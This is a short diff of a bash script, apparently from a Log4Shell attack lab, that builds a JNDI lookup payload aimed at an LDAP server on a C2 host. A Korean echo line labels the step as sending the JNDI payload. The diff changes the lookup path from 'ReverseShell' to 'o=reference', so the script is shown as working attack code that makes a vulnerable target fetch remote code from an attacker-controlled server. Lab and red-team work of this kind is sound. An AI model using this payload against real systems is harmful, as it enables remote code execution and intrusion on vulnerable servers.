@@ -11,7 +11,7 @@ source "$SCRIPT_DIR/../common/targets.env"
 
 C2="$C2_EC2_PRIVATE"
 LDAP_PORT="$KALI_LDAP_PORT"
-JNDI_STRING="\${jndi:ldap://${C2}:${LDAP_PORT}/ReverseShell}"
+JNDI_STRING="\${jndi:ldap://${C2}:${LDAP_PORT}/o=reference}"
 
 echo "=============================================="
 echo " 1단계: JNDI 페이로드 전송"
